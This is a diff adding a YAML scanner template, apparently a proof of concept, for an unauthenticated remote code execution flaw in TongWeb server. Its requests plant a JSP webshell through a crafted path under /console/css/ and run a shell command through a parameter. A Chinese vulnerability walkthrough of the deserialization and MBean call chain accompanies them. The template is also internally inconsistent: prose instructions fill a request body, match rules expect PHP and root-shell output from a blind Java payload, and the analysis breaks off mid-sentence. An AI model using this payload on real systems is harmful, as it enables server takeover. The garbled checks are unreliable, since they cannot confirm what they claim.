@@ -1,0 +1,150 @@
+Id:
+VulnIde: 'vuln-Tss-4754'
+Name: '东方通 tongweb应用服务器 未授权远程代码执行漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/console/notinrealm/rest/commons/location'
+    Headers: |-
+      Accept: */*
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/104.0.5112.102 Safari/537.36
+    PostData: |-
+      修改exp，然后运行。（不要重复运行）
+      随后会在css目录下生成shell文件
+      最后直接访问就能执行命令
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '/console/css/<%25%3dRuntime.getRuntime().exec(request.getParameter(String.valueOf(2))).getInputStream()%25>.jsp'
+    Headers: |-
+      Accept: */*
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/104.0.5112.102 Safari/537.36
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      2=touch+/tmp/abc2023
+      命令无回显。
+      收起
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】东方通 tongweb应用服务器 未授权远程代码执行漏洞
+  
+  【复现要点（语料节选）】
+  %3Cbr%3E东方通 tongweb应用服务器 未授权远程代码执行漏洞，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+   %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240516/\u4e1c\u65b9\u901atongweb\u5e94\u7528\u670d\u52a1\u5668\u672a\u6388\u6743\u8fdc\u7a0b\u4ee3\u7801\u6267\u884c\u6f0f\u6d1e.docx" title="东方通 tongweb应用服务器 未授权远程代码执行漏洞.docx"%3E东方通 tongweb应用服务器 未授权远程代码执行漏洞.docx%3C/a%3E %3C/img%3E
+  %3C/p%3E
+  %3Cbr%3E%3Cbr%3E
+  
+  代码分析
+  漏洞分析:
+  入口点
+  进入 HttpInvokerServiceExporter
+  查看 readRemoteInvocation 方法
+  下面的InpuStream 是一个反序列化漏洞修复类
+  里面重写了resolveClass 并加入了白名单
+  然后在 doReadRemoteInvocation
+  进行了readObject()
+  也就是说现在只能反序列化白名单中的内容
+  这里选择反序列化的类为RemoteInvocation 类
+  这里反序列化后传入了invokeAndCreateResult 方法
+  这里进行了调用
+  所以说如果要进入里面必须是RemoteInvocation 类型
+  这里选择的是
+  org.springframework.remoting.support.RemoteInvocation
+  这里面设置了调用的方法名与参数类型及参数
+  这里调用 将齐内容设置为com.tongweb.common.remotecall.RemoteInvocation
+  类的call方法
+  仔细查看即可发现，这个方法可以调用任意的mbean
+  只需要经过checkCall方法的检验就可以
+  查看这个方法其实在使用安装的绝对路径再利用
+  只需要方法[/console/notinrealm/rest/commons/location](http://192.168.186.131:9060/console/notinrealm/rest/commons/location" \t "_blank)接口获取路径
+  即可。
+  然后调用mbean 中
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-5626）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=105626
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 东方通 tongweb应用服务器 未授权远程代码执行漏洞
+    Description: |
+      【语料描述】东方通 tongweb应用服务器 未授权远程代码执行漏洞
+      
+      【复现要点（语料节选）】
+      %3Cbr%3E东方通 tongweb应用服务器 未授权远程代码执行漏洞，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+       %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240516/\u4e1c\u65b9\u901atongweb\u5e94\u7528\u670d\u52a1\u5668\u672a\u6388\u6743\u8fdc\u7a0b\u4ee3\u7801\u6267\u884c\u6f0f\u6d1e.docx" title="东方通 tongweb应用服务器 未授权远程代码执行漏洞.docx"%3E东方通 tongweb应用服务器 未授权远程代码执行漏洞.docx%3C/a%3E %3C/img%3E
+      %3C/p%3E
+      %3Cbr%3E%3Cbr%3E
+      
+      代码分析
+      漏洞分析:
+      入口点
+      进入 HttpInvokerServiceExporter
+      查看 readRemoteInvocation 方法
+      下面的InpuStream 是一个反序列化漏洞修复类
+      里面重写了resolveClass 并加入了白名单
+      然后在 doReadRemoteInvocation
+      进行了readObject()
+      也就是说现在只能反序列化白名单中的内容
+      这里选择反序列化的类为RemoteInvocation 类
+      这里反序列化后传入了invokeAndCreateResult 方法
+      这里进行了调用
+      所以说如果要进入里面必须是RemoteInvocation 类型
+      这里选择的是
+      org.springframework.remoting.support.RemoteInvocation
+      这里面设置了调用的方法名与参数类型及参数
+      这里调用 将齐内容设置为com.tongweb.common.remotecall.RemoteInvocation
+      类的call方法
+      仔细查看即可发现，这个方法可以调用任意的mbean
+      只需要经过checkCall方法的检验就可以
+      查看这个方法其实在使用安装的绝对路径再利用
+      只需要方法[/console/notinrealm/rest/commons/location](http://192.168.186.131:9060/console/notinrealm/rest/commons/location" \t "_blank)接口获取路径
+      即可。
+      然后调用mbean 中
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-5626）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-5626)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-5626). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
